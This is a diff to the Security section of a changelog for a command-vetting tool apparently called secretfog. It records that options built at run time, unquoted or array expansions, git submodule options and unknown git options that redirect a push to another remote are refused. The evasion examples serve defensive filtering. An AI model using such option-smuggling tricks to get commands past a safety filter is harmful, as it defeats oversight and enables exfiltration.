@@ -8,7 +8,7 @@ All notable changes to this project are documented here. The format follows
 
 ### Security
 
-- An option whose name is built at run time (`"--e$(printf x)ecute=…"`, `"-$(printf t)"`) or an unquoted variable or substitution that may split into options (`$OPTS`, `cp -b$X`) is refused in the readers of every tool secretfog knows, the database clients and the file-writing commands included. Quoting is read per expansion (`""$X` still splits), and a word that is only a variable (`"$OPT"`, `"$DATABASE_URL"`) is refused where an option could stand, since it may hold one. A quoted variable as an option's value (`-d "$BODY"`, `-d"$BODY"`) is still fine.
+- An option whose name is built at run time (`"--e$(printf x)ecute=…"`, `"-$(printf t)"`) or an unquoted variable or substitution that may split into options (`$OPTS`, `cp -b$X`) is refused in the readers of every tool secretfog knows, the database clients and the file-writing commands included. Quoting is read per expansion (`""$X` still splits, and so do `"$@"` and `"${a[@]}"`), and a word that is only a variable (`"$OPT"`, `"$DATABASE_URL"`) is refused where an option could stand, since it may hold one. A quoted variable as an option's value (`-d "$BODY"`, `-d"$BODY"`) is still fine.
 - git with submodules (`--recursive`, `--recurse-submodules`, `--remote-submodules`, `-c submodule.*`) is refused: their URLs are in the repository, not the command.
 - git refuses an option it does not know when any word follows it, not only an address: `git push --repo ./x evilremote` read `./x` as a local path while git pushed to `evilremote`.
 
